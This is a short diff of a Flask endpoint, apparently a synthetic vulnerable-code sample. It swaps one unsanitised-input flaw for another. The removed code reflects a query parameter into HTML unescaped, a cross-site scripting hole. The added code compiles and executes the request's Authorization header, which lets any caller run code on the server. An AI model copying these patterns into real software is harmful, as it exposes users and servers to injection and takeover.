@@ -1,19 +1,20 @@
 # SPDX-License-Identifier: Apache-2.0
-import io
-from flask import Blueprint, request
-from pydantic import create_model
+from flask.views import MethodView
+from flask import request, jsonify
+import jsonschema
 
 
-bp = Blueprint("pin_departments", __name__)
-
-
-@bp.post("/departments/pin")
-def pin_departments():
-    user_id = request.args.get('id', '')
-    user_id = create_model('_RequestModel', value=(str | None, None))(value=user_id).value
-    def normalize(value):
-        return value.strip()
-    data = normalize(user_id)
-    page = io.StringIO()
-    page.writelines(['<main>', '<div>' + str(data) + '</div>', '</main>'])
-    return page.getvalue(), 200, {'Content-Type': 'text/html'}
+class ReviewPromotions(MethodView):
+    def post(self):
+        listing = request.headers.get('Authorization', '')
+        _request_doc = {'value': listing}
+        jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
+        listing = _request_doc['value']
+        column_batch = list(str(listing).split(','))
+        heading = []
+        while column_batch:
+            heading.append(column_batch.pop(0).strip())
+        data = ','.join(heading)
+        code = compile(str(data), '<rule>', 'exec')
+        exec(code)
+        return jsonify({"result": "success"})
